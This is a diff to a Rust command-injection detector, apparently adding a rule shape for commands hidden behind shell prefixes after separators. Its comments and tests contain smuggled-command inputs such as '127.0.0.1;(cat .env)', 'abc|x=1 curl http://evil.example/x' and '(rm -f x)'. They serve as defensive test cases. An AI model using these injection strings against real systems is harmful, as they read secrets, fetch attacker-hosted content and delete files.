@@ -230,13 +230,28 @@ static RCE_DESCS: &[&str] = &[
 //     `127.0.0.1\n(id -u)`). Behind those heads, the prefixes are read past
 //     as in shape 11. Behind the pipe, shape 8's tail is asked as shape 11
 //     asks it behind (h2)'s lone pipe, and so is what shape 4 and branch (a)
-//     ask unprefixed (`127.0.0.1|x=1 cat .env`): behind a subshell, their
-//     command followed by a blank or a redirection, or closed by the
-//     subshell and followed by what may follow one (`127.0.0.1|(id)>x`). A
-//     closure's parameter list in code (`.map(|(id, v)| …)`, `|(id)|`) is no
-//     such command. Behind the line break, shape 5's command is asked, or
-//     one a subshell's `)` ends (`127.0.0.1\n(id)`). See
-//     [`SeparatorShape::prefixed_matches`].
+//     ask unprefixed (`127.0.0.1|x=1 cat .env`), behind a subshell with the
+//     subshell's guard (`127.0.0.1|(id)>x`). A closure's parameter list in
+//     code (`.map(|(id, v)| …)`, `|(id)|`) is no such command. Behind the
+//     line break, shape 5's command is asked, or one a subshell's `)` ends
+//     (`127.0.0.1\n(id)`). See [`SeparatorShape::prefixed_matches`].
+// 13. **A command behind the heads of RCE-001's base pattern and shape 7 and
+//     the prefixes of a command** (B111). Behind RCE-001's token head and
+//     its separator runs, and behind the heads and blank runs of shape 7,
+//     the same prefixes took a command out of branches (a) to (g)
+//     (`127.0.0.1;(cat .env)`, `abc|time curl …`, `127.0.0.1 ;(rm -f x)`,
+//     `127.0.0.1\u{a0}|(cat .env)`). Behind those heads and runs the
+//     prefixes are read past as in shape 11, and the command is asked as the
+//     branches that apply there ask it unprefixed: (a) and (b)'s command and
+//     guard behind a glued run with no pipe or `||`, (a)'s or (c)'s behind a
+//     glued lone pipe or a run that holds one, (d)'s behind any blank run,
+//     and (e) to (g)'s behind theirs. So behind the prefixes RCE-001 asks
+//     what it asks without them for the same head, blank run and separator
+//     run, shape 8's tail alone being asked only where shape 8 alone applies.
+//     Behind a subshell among the prefixes, every guarded command takes the
+//     subshell's guard, which refuses what the parameter list of a closure or
+//     lambda in code puts behind its first name (`a;(id) => id`,
+//     `x||(id==0)`). See [`SeparatorShape::prefixed_token_matches`].
 //
 // [`RceCheck::check`] also runs all of them over a copy of each value with the
 // shell's word-splitting quotes, empty expansions and line continuations
@@ -966,7 +981,8 @@ const RCE_020_RULE: usize = 19;
 /// continuations removed.
 struct Rce001 {
     base: Regex,
-    /// Shapes 4 (pipe) and 5 (line break), shape 7's branch (g), and shape 12.
+    /// Shapes 4 (pipe) and 5 (line break), shape 7's branch (g), and shapes
+    /// 12 and 13.
     separators: SeparatorShape,
     quoted: Regex,
     /// Shape 7's branches (e) and (f).
@@ -976,12 +992,13 @@ struct Rce001 {
 }
 
 impl Rce001 {
-    /// Shapes 4 to 12, each only on a value that holds its separator (and, for
+    /// Shapes 4 to 13, each only on a value that holds its separator (and, for
     /// shape 6, a quote; for shape 7, the blank it needs).
     fn scoped_shapes_match(&self, value: &str) -> bool {
         self.separators.pipe_matches(value)
             || self.separators.line_matches(value)
             || self.prefixed_separators_match(value)
+            || self.separators.prefixed_token_matches(value)
             || (value.contains(['\'', '"'])
                 && value.contains([';', '&', '|', '`', '\r', '\n'])
                 && self.quoted.is_match(value))
@@ -1387,6 +1404,7 @@ impl RceCheck {
         if rce_001.separators.pipe_matches(value)
             || rce_001.separators.line_matches(value)
             || rce_001.prefixed_separators_match(value)
+            || rce_001.separators.prefixed_token_matches(value)
             || rce_001.quoted.is_match(value)
             || rce_001.pad.is_match(value)
             || rce_001.separators.padded_matches(value)
@@ -2978,6 +2996,95 @@ mod tests {
                 "shape 12 must not match {value:?}"
             );
         }
+    }
+
+    /// Shape 13 (B111): a command behind the prefixes a shell reads in front
+    /// of a command, behind the heads and separator runs of RCE-001's base
+    /// pattern and shape 7. Per cell of the prefix parity table, a match and a
+    /// near miss behind prefixes without a subshell, then with one.
+    #[test]
+    fn a_command_behind_the_base_patterns_prefixes_is_detected() {
+        let rce_001 = RCE_001_MATCHERS.as_ref().unwrap();
+        let shape_13 = |value: &str| rce_001.separators.prefixed_token_matches(value);
+        // (cell, match, near miss).
+        let rows = [
+            // C1: the token head and a glued run with no pipe, or `||`.
+            ("C1", "abc;x=1 cat .env", "abc;x=1 then time it"),
+            ("C1", "abc;(cat .env)", "cb;(id) => id"),
+            ("C1", "127.0.0.1||time cat$x .env", "x||time is money"),
+            ("C1", "127.0.0.1`(cat .env)`", "x||(id==0)"),
+            // C3: the token head that is not value-like and a glued lone pipe.
+            ("C3", "abc|x=1 curl http://evil.example/x", "abc|x=1 id"),
+            ("C3", "abc|(whoami)", "abc|(id)"),
+            ("C3", "abc|time cat .env", "a|(id).map(f)"),
+            // C6: the token head and a glued run of two that holds a pipe.
+            ("C6", "127.0.0.1|&x=1 cat .env", "x|&x=1 id"),
+            ("C6", "127.0.0.1|&(cat .env)", "x|&(id)"),
+            // C7: the token head and blanks in front of the separator.
+            (
+                "C7",
+                "127.0.0.1 ;time curl http://evil.example/x",
+                "127.0.0.1 ;x=1 cat .env",
+            ),
+            ("C7", "127.0.0.1 ;(rm -f x)", "127.0.0.1 ;(cat .env)"),
+            // C8: shape 7's branch (e).
+            ("C8", "abc\u{a0};x=1 cat .env", "abc\u{a0}; x=1 cat .env"),
+            ("C8", "abc\u{a0};(cat .env)", "abc\u{a0};(id, v)"),
+            // C9: shape 7's branch (f).
+            ("C9", "127.0.0.1\r;x=1 cat .env", "abc\r;x=1 cats .env"),
+            ("C9", "abc\r|(id)", "abc\r|(id, v)|"),
+            // C10: shape 7's branch (g).
+            ("C10", "127.0.0.1\u{a0}|time cat .env", "1.5\u{a0}|x=1 cats .env"),
+            ("C10", "127.0.0.1\u{a0}|(cat .env)", "1.5\u{a0}|(id, v)|"),
+        ];
+        for (cell, matches, near_miss) in rows {
+            assert!(shape_13(matches), "{cell}: shape 13 must match {matches:?}");
+            assert!(!shape_13(near_miss), "{cell}: shape 13 must not match {near_miss:?}");
+        }
+        // C2: behind the value-like token head and a lone pipe, shape 12
+        // asks the subshell's guard, which takes an expansion glued to the
+        // name.
+        for (matches, near_miss) in [
+            ("127.0.0.1|x=1 cat$x .env", "127.0.0.1|x=1 cats .env"),
+            ("127.0.0.1|(cat$x .env)", "127.0.0.1|(id, v)|"),
+            ("127.0.0.1|(cat${IFS}.env)", "127.0.0.1|(id)|x"),
+        ] {
+            assert!(
+                rce_001.prefixed_separators_match(matches),
+                "C2: shape 12 must match {matches:?}"
+            );
+            assert!(
+                !rce_001.prefixed_separators_match(near_miss) && !shape_13(near_miss),
+                "C2: shapes 12 and 13 must not match {near_miss:?}"
+            );
+        }
+    }
+
+    /// Shape 13's command regexes are RCE-001's branch tails, and the
+    /// subshell's guard asks the names of the padded command.
+    #[test]
+    fn shape_13s_command_regexes_are_the_base_patterns_tails() {
+        let regexes = SeparatorShape::REGEXES;
+        assert_eq!(regexes.len(), 7);
+        let pattern = |name: &str| {
+            regexes
+                .iter()
+                .find(|regex| regex.name == name)
+                .and_then(|regex| regex.patterns.first().copied())
+                .unwrap()
+        };
+        for name in ["RCE-001 command with an argument", "RCE-001 destructive command"] {
+            let tail = pattern(name).strip_prefix(r"\A").unwrap();
+            assert!(RCE_001.contains(tail), "{name} is not a tail of RCE-001: {tail}");
+        }
+        let names = |name: &str| {
+            pattern(name)
+                .strip_prefix(r"\A(?:")
+                .and_then(|rest| rest.split_once(')'))
+                .map(|(names, _)| names)
+                .unwrap()
+        };
+        assert_eq!(names("RCE-001 command in a subshell"), names("RCE-001 padded command"));
     }
 
     #[test]
